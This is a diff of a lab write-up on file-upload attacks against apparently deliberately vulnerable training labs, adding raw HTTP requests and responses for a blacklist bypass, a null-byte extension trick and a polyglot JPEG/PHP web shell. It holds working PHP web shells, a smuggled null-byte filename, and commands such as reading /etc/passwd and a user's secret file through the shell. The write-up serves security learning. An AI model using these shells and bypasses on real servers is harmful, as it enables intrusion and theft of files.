-![In the screenshot: Secret — file_get_contents output (/home/carlos/secret)](images/04-web-shell-upload-via-extension-blacklist-bypass/13-secret.png)
+Response:
 
-![In the screenshot: Submit solution — paste the secret as Answer](images/04-web-shell-upload-via-extension-blacklist-bypass/14-answer-submit.png)
+```
+HTTP/2 403 Forbidden
+Date: Sun, 06 Dec 2026 10:04:08 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Content-Type: text/html; charset=iso-8859-1
+X-Frame-Options: SAMEORIGIN
+Content-Length: 277
 
-![In the screenshot: extension blacklist bypass](images/04-web-shell-upload-via-extension-blacklist-bypass/15-lab-completed.png)
+<!DOCTYPE HTML PUBLIC "-//IETF//DTD HTML 2.0//EN">
+<html>
+<head>
+<title>403 Forbidden</title>
+</head>
+<body>
+<h1>Forbidden</h1>
+<p>You don't have permission to access this resource.</p>
+<hr>
+<address>Apache/2.4.41 (Ubuntu) Server at 6a2b15bb3f00 Port 80</address>
+</body>
+</html>
+```
+
+Uploading a shell with the `.133t` extension (not blacklisted, now handled as PHP):
+
+```http
+POST /my-account/avatar HTTP/2
+Host: 0a580076040d91088020f8020062009c.web-security-academy.net
+Cookie: session=7g0TNxkSq2I7ZgUkyvuS2hhe4GKONhrk
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: multipart/form-data; boundary=----geckoformboundary9fb3f25f3cOecf9715a6e20423bb8
+Content-Length: 536
+Origin: https://0a580076040d91088020f8020062009c.web-security-academy.net
+Referer: https://0a580076040d91088020f8020062009c.web-security-academy.net/my-account?id=wiener
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+
+------geckoformboundary9fb3f25f3cOecf9715a6e20423bb8
+Content-Disposition: form-data; name="avatar"; filename="collect-secret.133t"
+Content-Type: application/x-php
+
+<?php echo file_get_contents('/home/carlos/secret'); ?>
+------geckoformboundary9fb3f25f3cOecf9715a6e20423bb8
+Content-Disposition: form-data; name="user"
+
+wiener
+------geckoformboundary9fb3f25f3cOecf9715a6e20423bb8--
+```
+
+Response:
+
+```
+HTTP/2 200 OK
+Date: Sun, 06 Dec 2026 10:06:10 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Vary: Accept-Encoding
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 140
+
+The file avatars/collect-secret.133t has been uploaded.
+```
+
+Accessing the shell:
+
+```http
+GET /files/avatars/collect-secret.133t HTTP/2
+Host: 0a580076040d91088020f8020062009c.web-security-academy.net
+Cookie: session=7g0TNxkSq2I7ZgUkyvuS2hhe4GKONhrk
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+```
+
+Response:
+
+```
+HTTP/2 200 OK
+Date: Sun, 06 Dec 2026 10:06:38 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 32
+
+bwhiasFen7Jrkyg95mIRTUGERSSPqLIE4
+```
+
+The secret `bwhiasFen7Jrkyg95mIRTUGERSSPqLIE4` is submitted to solve the lab.
 
 </details>
 
@@ -243,60 +585,171 @@ An upload feature is the server accepting a parcel from a stranger and shelving 
 <details>
 <summary>5. Web shell upload via obfuscated file extension</summary>
 
-**What I did:**
-
-1. Log in with `wiener:peter` and open **My account**.
-2. Try uploading `collect-secret.php`. The server rejects it (`Sorry, only JPG & PNG files are allowed`).
-3. Obfuscate the extension so the blacklist only sees the trailing `.jpg`: The upload succeeds, but Apache serves it as an image (not executed).
-
-```
-   filename="collect-secret.php.jpg"
-```
-
-4. Use a null byte to truncate the saved filename back to `.php`:
-
-```
-   filename="collect-secret.php%00.jpg"
-```
-
-5. Request `GET /files/avatars/collect-secret.php`. The file runs as PHP.
-6. The response returns the secret. Submit it.
-
-**Why it worked:** A double extension passes the JPG check, and the null byte (`%00`) truncates the saved file name to `.php`, so the stored file executes as PHP.
-
 **Screenshots:**
 
-![In the screenshot: Login page — lab: obfuscated file extension](images/05-web-shell-upload-via-obfuscated-file-extension/01-login.png)
+![Login](images/05-web-shell-upload-via-obfuscated-file-extension/01-login.png)
+![My Account](images/05-web-shell-upload-via-obfuscated-file-extension/02-my-account.png)
+![Payload folder](images/05-web-shell-upload-via-obfuscated-file-extension/03-payload-folder.png)
+![My Account 2](images/05-web-shell-upload-via-obfuscated-file-extension/04-my-account-2.png)
+![JPG PNG only](images/05-web-shell-upload-via-obfuscated-file-extension/05-jpg-png-only.png)
+![HTTP history](images/05-web-shell-upload-via-obfuscated-file-extension/06-http-history.png)
+![Repeater POST php](images/05-web-shell-upload-via-obfuscated-file-extension/07-repeater-post-php.png)
+![Upload php.jpg](images/05-web-shell-upload-via-obfuscated-file-extension/08-upload-php-jpg.png)
+![Get php.jpg](images/05-web-shell-upload-via-obfuscated-file-extension/09-get-php-jpg.png)
+![Not executed](images/05-web-shell-upload-via-obfuscated-file-extension/10-not-executed.png)
+![ASCII table](images/05-web-shell-upload-via-obfuscated-file-extension/11-ascii-table.png)
+![Upload nullbyte](images/05-web-shell-upload-via-obfuscated-file-extension/12-upload-nullbyte.png)
+![Get php](images/05-web-shell-upload-via-obfuscated-file-extension/13-get-php.png)
+![Secret](images/05-web-shell-upload-via-obfuscated-file-extension/14-secret.png)
+![My account 3](images/05-web-shell-upload-via-obfuscated-file-extension/15-my-account-3.png)
+![Secret retrieved via obfuscated file extension](images/05-web-shell-upload-via-obfuscated-file-extension/16-lab-completed.png)
 
-![In the screenshot: My Account — logged in as wiener:peter](images/05-web-shell-upload-via-obfuscated-file-extension/02-my-account.png)
+The lab allows only `image/jpeg` and `image/png` extensions. Uploading `collect-secret.php.jpg` passes the extension check but is served as an image (not executed as PHP):
 
-![In the screenshot: Payload folder — collect-secret.php](images/05-web-shell-upload-via-obfuscated-file-extension/03-payload-folder.png)
+```http
+POST /my-account/avatar HTTP/2
+Host: 0acd006a03b932a8818408c300e60076.web-security-academy.net
+Cookie: session=axpj8RSMVErlYS4S9eVRRt131odadnho
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: multipart/form-data; boundary=----geckoformboundary3c157071ac984f69e3335aSbo306515
+Content-Length: 541
+Origin: https://0acd006a03b932a8818408c300e60076.web-security-academy.net
+Referer: https://0acd006a03b932a8818408c300e60076.web-security-academy.net/my-account?id=wiener
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
 
-![In the screenshot: My Account — before upload](images/05-web-shell-upload-via-obfuscated-file-extension/04-my-account-2.png)
+------geckoformboundary3c157071ac984f69e3335aSbo306515
+Content-Disposition: form-data; name="avatar"; filename="collect-secret.php.jpg"
+Content-Type: application/x-php
 
-![In the screenshot: Upload rejected — 'Sorry, only JPG & PNG files are allowed'](images/05-web-shell-upload-via-obfuscated-file-extension/05-jpg-png-only.png)
+<?php echo file_get_contents('/home/carlos/secret'); ?>
+------geckoformboundary3c157071ac984f69e3335aSbo306515--
+```
 
-![In the screenshot: Burp HTTP history — upload request](images/05-web-shell-upload-via-obfuscated-file-extension/06-http-history.png)
+Response:
 
-![In the screenshot: Repeater — POST /my-account/avatar (php blocked)](images/05-web-shell-upload-via-obfuscated-file-extension/07-repeater-post-php.png)
+```
+HTTP/2 200 OK
+Date: Sun, 06 Dec 2026 10:43:39 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Vary: Accept-Encoding
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 143
 
-![In the screenshot: Upload obfuscated name — filename='collect-secret.php.jpg' (200)](images/05-web-shell-upload-via-obfuscated-file-extension/08-upload-php-jpg.png)
+The file avatars/collect-secret.php.jpg has been uploaded.
+```
 
-![In the screenshot: Repeater — GET /files/avatars/collect-secret.php.jpg (served as image)](images/05-web-shell-upload-via-obfuscated-file-extension/09-get-php-jpg.png)
+Accessing `collect-secret.php.jpg` serves it as `image/jpeg` and the PHP is not executed:
 
-![In the screenshot: Not executed — .jpg served as image, PHP not run](images/05-web-shell-upload-via-obfuscated-file-extension/10-not-executed.png)
+```http
+GET /files/avatars/collect-secret.php.jpg HTTP/2
+Host: 0acd006a03b932a8818408c300e60076.web-security-academy.net
+Cookie: session=axpj8RSMVErlYS4S9eVRRt131odadnho
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+```
 
-![In the screenshot: Reference — ASCII table (for %00 null byte)](images/05-web-shell-upload-via-obfuscated-file-extension/11-ascii-table.png)
+Response:
 
-![In the screenshot: Upload with null byte — filename='collect-secret.php%00.jpg' (200)](images/05-web-shell-upload-via-obfuscated-file-extension/12-upload-nullbyte.png)
+```
+HTTP/2 200 OK
+Date: Sun, 06 Dec 2026 10:44:42 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Last-Modified: Sun, 06 Dec 2026 10:43:39 GMT
+ETag: "38-661f4ace4ifso1"
+Accept-Ranges: bytes
+Content-Type: image/jpeg
+X-Frame-Options: SAMEORIGIN
+Content-Length: 56
 
-![In the screenshot: Repeater — GET /files/avatars/collect-secret.php (runs as PHP)](images/05-web-shell-upload-via-obfuscated-file-extension/13-get-php.png)
+<?php echo file_get_contents('/home/carlos/secret'); ?>
+```
 
-![In the screenshot: Secret — file_get_contents output (/home/carlos/secret)](images/05-web-shell-upload-via-obfuscated-file-extension/14-secret.png)
+Using a null byte (`%00`) to truncate the `.jpg` extension so the file is saved as `collect-secret.php`:
 
-![In the screenshot: My Account — refresh](images/05-web-shell-upload-via-obfuscated-file-extension/15-my-account-3.png)
+```
+ASCII null byte: NUL = 0x00 = %00
+```
 
-![In the screenshot: obfuscated file extension](images/05-web-shell-upload-via-obfuscated-file-extension/16-lab-completed.png)
+```http
+POST /my-account/avatar HTTP/2
+Host: 0acd006a03b932a8818408c300e60076.web-security-academy.net
+Cookie: session=axpj8RSMVErlYS4S9eVRRt131odadnho
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: multipart/form-data; boundary=----geckoformboundary3c157071ac984f69e3335aSbo306515
+Content-Length: 544
+Origin: https://0acd006a03b932a8818408c300e60076.web-security-academy.net
+Referer: https://0acd006a03b932a8818408c300e60076.web-security-academy.net/my-account?id=wiener
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+
+------geckoformboundary3c157071ac984f69e3335aSbo306515
+Content-Disposition: form-data; name="avatar"; filename="collect-secret.php%00.jpg"
+Content-Type: application/x-php
+
+<?php echo file_get_contents('/home/carlos/secret'); ?>
+------geckoformboundary3c157071ac984f69e3335aSbo306515--
+```
+
+Response:
+
+```
+HTTP/2 200 OK
+Date: Sun, 06 Dec 2026 10:46:06 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Vary: Accept-Encoding
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 139
+
+The file avatars/collect-secret.php has been uploaded.
+```
+
+Accessing the shell:
+
+```http
+GET /files/avatars/collect-secret.php HTTP/2
+Host: 0acd006a03b932a8818408c300e60076.web-security-academy.net
+Cookie: session=axpjBRSMVErlYS4s9eVRRt13Lod4dmho
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+```
+
+Response:
+
+```
+HTTP/2 200 OK
+Date: Sun, 06 Dec 2026 10:46:46 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 32
+
+YWHKf8k6VLtGM7VGMz7ZxrkCLrBEgbwV
+```
+
+The secret `YWHKf8k6VLtGM7VGMz7ZxrkCLrBEgbwV` is submitted to solve the lab.
 
 </details>
 
@@ -305,87 +758,279 @@ An upload feature is the server accepting a parcel from a stranger and shelving 
 <details>
 <summary>6. Remote code execution via polyglot web shell upload</summary>
 
-**What I did:**
-
-1. Log in with `wiener:peter` and open **My account**.
-2. Try uploading a normal `collect-secret.php.jpg`. Rejected (`Error: file is not a valid image`).
-3. Build a **polyglot** file `rce.php` that is a valid JPEG with PHP appended. No ExifTool needed, just glue a real JPEG and the code together: `shell.php` contains: The file keeps the JPEG header (passes the image check) and still ends with PHP.
-
-```
-   cat any-valid.jpg shell.php > rce.php
-```
-
-```
-   <?php echo system($_GET['command']); ?>
-```
-
-4. Upload `rce.php` with `Content-Type: image/jpeg`. The content check sees a valid image and accepts it.
-5. Request `GET /files/avatars/rce.php`. The PHP executes.
-6. Run commands via the `command` parameter:
-
-```
-/files/avatars/rce.php?command=id
-/files/avatars/rce.php?command=cat /etc/passwd
-/files/avatars/rce.php?command=cat /home/carlos/secret
-```
-
-7. The response returns the secret. Submit it.
-
-**Why it worked:** The polyglot file starts with valid JPEG data, so it passes the image/content check, but it also contains PHP code that executes when the file is requested as `.php`.
-
 **Screenshots:**
 
-![In the screenshot: Login page — lab: polyglot web shell](images/06-remote-code-execution-via-polyglot-web-shell-upload/01-login.png)
+![Login](images/06-remote-code-execution-via-polyglot-web-shell-upload/01-login.png)
+![My Account](images/06-remote-code-execution-via-polyglot-web-shell-upload/02-my-account.png)
+![Payload folder](images/06-remote-code-execution-via-polyglot-web-shell-upload/03-payload-folder.png)
+![Lab not done](images/06-remote-code-execution-via-polyglot-web-shell-upload/04-lab-not-done.png)
+![Upload php.jpg error](images/06-remote-code-execution-via-polyglot-web-shell-upload/05-upload-phpjpg-error.png)
+![HTTP history](images/06-remote-code-execution-via-polyglot-web-shell-upload/06-http-history.png)
+![Repeater post rce](images/06-remote-code-execution-via-polyglot-web-shell-upload/07-repeater-post-rce.png)
+![Polyglot research](images/06-remote-code-execution-via-polyglot-web-shell-upload/08-polyglot-research.png)
+![File manager rce jpg](images/06-remote-code-execution-via-polyglot-web-shell-upload/09-file-manager-rce-jpg.png)
+![My account 2](images/06-remote-code-execution-via-polyglot-web-shell-upload/10-my-account-2.png)
+![Upload rce jpg](images/06-remote-code-execution-via-polyglot-web-shell-upload/11-upload-rce-jpg.png)
+![Post rce jpg](images/06-remote-code-execution-via-polyglot-web-shell-upload/12-post-rce-jpg.png)
+![Upload rce php polyglot](images/06-remote-code-execution-via-polyglot-web-shell-upload/13-upload-rce-php-polyglot.png)
+![Get rce php](images/06-remote-code-execution-via-polyglot-web-shell-upload/14-get-rce-php.png)
+![Command id](images/06-remote-code-execution-via-polyglot-web-shell-upload/15-command-id.png)
+![Command passwd](images/06-remote-code-execution-via-polyglot-web-shell-upload/16-command-passwd.png)
+![Get rce](images/06-remote-code-execution-via-polyglot-web-shell-upload/17-get-rce.png)
+![Command secret](images/06-remote-code-execution-via-polyglot-web-shell-upload/18-command-secret.png)
+![Command secret uniq](images/06-remote-code-execution-via-polyglot-web-shell-upload/19-command-secret-uniq.png)
+![My account 3](images/06-remote-code-execution-via-polyglot-web-shell-upload/20-my-account-3.png)
+![Secret retrieved via polyglot web shell upload](images/06-remote-code-execution-via-polyglot-web-shell-upload/21-lab-completed.png)
 
-![In the screenshot: My Account — logged in as wiener:peter](images/06-remote-code-execution-via-polyglot-web-shell-upload/02-my-account.png)
+The lab validates that uploaded files are valid images. A plain PHP shell (`rce.php`) is rejected:
 
-![In the screenshot: Payload folder — collect-secret.php](images/06-remote-code-execution-via-polyglot-web-shell-upload/03-payload-folder.png)
+```
+Error: file is not a valid image
+Sorry, there was an error uploading your file.
+```
 
-![In the screenshot: not done yet](images/06-remote-code-execution-via-polyglot-web-shell-upload/04-lab-not-done.png)
+Payload (`rce.php`):
 
-![In the screenshot: Upload rejected — 'Error: file is not a valid image'](images/06-remote-code-execution-via-polyglot-web-shell-upload/05-upload-phpjpg-error.png)
+```php
+<?php echo system($_GET['command']); ?>
+```
 
-![In the screenshot: Burp HTTP history — upload request](images/06-remote-code-execution-via-polyglot-web-shell-upload/06-http-history.png)
+Creating a polyglot file: a valid JPEG image with embedded PHP code in its metadata/EXIF section. The file `rce.jpg` contains JPEG headers plus a PHP payload:
 
-![In the screenshot: Repeater — POST /my-account/avatar (rce.php)](images/06-remote-code-execution-via-polyglot-web-shell-upload/07-repeater-post-rce.png)
+```http
+POST /my-account/avatar HTTP/2
+Host: 0ae20020048ce951811f163e00fd0057.web-security-academy.net
+Cookie: session=1TGSG7AnRnlLAjPtQSvPQRkhVpSQbBg
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: multipart/form-data; boundary=----geckoformboundary4ab31a37370b2458697beafeasad4o6
+Content-Length: 366510
+Origin: https://0ae20020048ce951811f163e00fd0057.web-security-academy.net
+Referer: https://0ae20020048ce951811f163e00fd0057.web-security-academy.net/my-account
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
 
-![In the screenshot: Research — polyglot JPEG + PHP (valid image header + code)](images/06-remote-code-execution-via-polyglot-web-shell-upload/08-polyglot-research.png)
+------geckoformboundary4ab31a37370b2458697beafeasad4o6
+Content-Disposition: form-data; name="avatar"; filename="rce.jpg"
+Content-Type: image/jpeg
 
-![In the screenshot: File manager — rce.jpg polyglot file](images/06-remote-code-execution-via-polyglot-web-shell-upload/09-file-manager-rce-jpg.png)
+[JPEG binary data with embedded PHP payload]
+YOyaIFIF, , YAVExiFMM>F(, , yi, Photoshop 3.08BIMZ&Gyanhttp://ns.adobe.com/xap/1.0/<?xpacket
+...
+------geckoformboundary4ab31a37370b2458697beafeasad4o6--
+```
 
-![In the screenshot: My Account — before upload](images/06-remote-code-execution-via-polyglot-web-shell-upload/10-my-account-2.png)
+Response:
 
-![In the screenshot: Upload rce.jpg — valid JPEG, passes content check](images/06-remote-code-execution-via-polyglot-web-shell-upload/11-upload-rce-jpg.png)
+```
+HTTP/2 200 OK
+Date: Sun, 06 Dec 2026 13:25:34 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Vary: Accept-Encoding
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 128
 
-![In the screenshot: Repeater — POST rce.jpg (200)](images/06-remote-code-execution-via-polyglot-web-shell-upload/12-post-rce-jpg.png)
+The file avatars/rce.jpg has been uploaded.
+```
 
-![In the screenshot: Upload rce.php as image/jpeg — polyglot accepted (200)](images/06-remote-code-execution-via-polyglot-web-shell-upload/13-upload-rce-php-polyglot.png)
+Uploading the PHP payload as a polyglot `rce.php` with `Content-Type: image/jpeg`:
 
-![In the screenshot: Repeater — GET /files/avatars/rce.php executes the polyglot](images/06-remote-code-execution-via-polyglot-web-shell-upload/14-get-rce-php.png)
+```http
+POST /my-account/avatar HTTP/2
+Host: 0ae20020048ce951811f163e00fd0057.web-security-academy.net
+Cookie: session=1TGSG7AnRnlLAjPtQSvPQRkhVpSQbBg
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Content-Type: multipart/form-data; boundary=----geckoformboundary4ab31a37370b245869f7beat646ad496
+Content-Length: 366553
+Origin: https://0ae20020048ce951811f163e00fd0057.web-security-academy.net
+Referer: https://0ae20020048ce951811f163e00fd0057.web-security-academy.net/my-account
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
 
-![In the screenshot: RCE — /files/avatars/rce.php?command=id](images/06-remote-code-execution-via-polyglot-web-shell-upload/15-command-id.png)
+------geckoformboundary4ab31a37370b245869f7beat646ad496
+Content-Disposition: form-data; name="avatar"; filename="rce.php"
+Content-Type: image/jpeg
 
-![In the screenshot: RCE — ?command=cat /etc/passwd](images/06-remote-code-execution-via-polyglot-web-shell-upload/16-command-passwd.png)
+YOvaIFIF, , YaVExifMMY>F(, , yi, Photoshop 3.08BIMZsGyanhttp://ns.adobe.com/xap/1.0/<?xpacket begin="in;"
+id="WSMOMpCehiHzreSzNTczkcod" ?>
+<x:xmpmeta xmlns:x='adobe:ns:meta/' x:xmptk="Image::ExifTool 11.88">
+<rdf:RDF xmlns:rdf="http://www.w3.org/1999/02/22-rdf-syntax-ns#">
+<?php echo system($_GET['command']); ?>
+<rdf:Description rdf:about=''
+xmlns:tiff="http://ns.adobe.com/tiff/1.0/'>
+<tiff:ResolutionUnit>2</tiff:ResolutionUnit>
+<tiff:xResolution>300/1</tiff:xResolution>
+<tiff:YResolution>300/1</tiff:YResolution>
+</rdf:Description>
+<rdf:Description rdf:about=''
+xmlns:xmp='http://ns.adobe.com/xap/1.0/'>
+<xmp:CreatorTool>Adobe Stock Platforms/xmp:CreatorTool>
+</rdf:Description>
+------geckoformboundary4ab31a37370b245869f7beat646ad496--
+```
 
-![In the screenshot: Repeater — GET rce.php (command execution)](images/06-remote-code-execution-via-polyglot-web-shell-upload/17-get-rce.png)
+Response:
 
-![In the screenshot: RCE — ?command=cat /home/carlos/secret leaks the secret](images/06-remote-code-execution-via-polyglot-web-shell-upload/18-command-secret.png)
+```
+HTTP/2 200 OK
+Date: Sun, 06 Dec 2026 13:27:06 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Vary: Accept-Encoding
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 128
 
-![In the screenshot: RCE — ?command=cat /home/carlos/secret | uniq](images/06-remote-code-execution-via-polyglot-web-shell-upload/19-command-secret-uniq.png)
+The file avatars/rce.php has been uploaded.
+```
 
-![In the screenshot: My Account — refresh](images/06-remote-code-execution-via-polyglot-web-shell-upload/20-my-account-3.png)
+Accessing the polyglot shell with a command:
 
-![In the screenshot: polyglot web shell RCE](images/06-remote-code-execution-via-polyglot-web-shell-upload/21-lab-completed.png)
+```http
+GET /files/avatars/rce.php?command=id HTTP/2
+Host: 0ae20020048ce951811f163e00fd0057.web-security-academy.net
+Cookie: session=1TGSG7AnRnlLAjPtQSvPQRkhVpSQbBg
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0ae20020048ce951811f163e00fd0057.web-security-academy.net/my-account
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Priority: u=0, i
+Te: trailers
+```
 
-</details>
+Response:
 
----
+```
+HTTP/2 200 OK
+Date: Sun, 06 Dec 2026 13:30:57 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Vary: Accept-Encoding
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 366163
 
-<details>
-<summary>7. Web shell upload via race condition</summary>
+YOyaIFIF, , aVExifMmPoF(, , yi, Photoshop 3.08BIMZ.Gyanhttp://ns.adobe.com/xap/1.0/<?xpacket begin=" in
+id="WSMOMpCehiHzreSzNTezkcod" ?>
+<x:xmpmeta xmlns:x='adobe:ns:meta/' x:xmptk="Image::ExifTool 11.88">
+<rdf:RDF xmlns:rdf=http://www.w3.org/1999/02/22-rdf-syntax-ns#>
+uid=12002(carlos) gid=12002(carlos) groups=12002(carlos)
+uid=12002(carlos) gid=12002(carlos) groups=12002(carlos)
+<rdf:Description rdf:about=''
+```
 
-Status: Todo (not done yet).
+Listing `/home/carlos/`:
 
-**Screenshots:** none yet.
+```http
+GET /files/avatars/rce.php?command=ls+/home/carlos/ HTTP/2
+Host: 0ae20020048ce951811f163e00fd0057.web-security-academy.net
+Cookie: session=1TGSG7AnRnlLAjPtQSvPQRkhVpSQbBg
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0ae20020048ce951811f163e00fd0057.web-security-academy.net/my-account
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Priority: u=0, i
+Te: trailers
+```
+
+Response shows:
+
+```
+total 4
+-rw-rw-r-- 1 carlos carlos 32 Dec 6 13:13 secret
+-rw-rw-r-- 1 carlos carlos 32 Dec 6 13:13 secret
+```
+
+Reading the secret:
+
+```http
+GET /files/avatars/rce.php?command=cat+/home/carlos/secret HTTP/2
+Host: 0ae20020048ce951811f163e00fd0057.web-security-academy.net
+Cookie: session=1TGSG7AnRnlLAjPtQSvPQRkhVpSQbBg
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0ae20020048ce951811f163e00fd0057.web-security-academy.net/my-account
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Priority: u=0, i
+Te: trailers
+```
+
+Response:
+
+```
+HTTP/2 200 OK
+Date: Sun, 06 Dec 2026 13:38:18 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Vary: Accept-Encoding
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 366114
+
+kuahwkrmztrDXPQHJyPMDFWgmb3QG56G
+```
+
+Also with `uniq`:
+
+```http
+GET /files/avatars/rce.php?command=cat+/home/carlos/secret+|+uniq HTTP/2
+Host: 0ae20020048ce951811f163e00fd0057.web-security-academy.net
+Cookie: session=1TGSG7AnRnlLAjPtQSvPQRkhVpSQbBg
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0ae20020048ce951811f163e00fd0057.web-security-academy.net/my-account
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Priority: u=0, i
+Te: trailers
+```
+
+Response:
+
+```
+HTTP/2 200 OK
+Date: Sun, 06 Dec 2026 13:39:04 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Vary: Accept-Encoding
+Content-Type: text/html; charset=UTF-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 366115
+
+kuahwkrmztrDXPQHJyPMDFWgmb3QG56G
+```
+
+The secret `kuahwkrmztrDXPQHJyPMDFWgmb3QG56G` is submitted to solve the lab.
 
 </details>
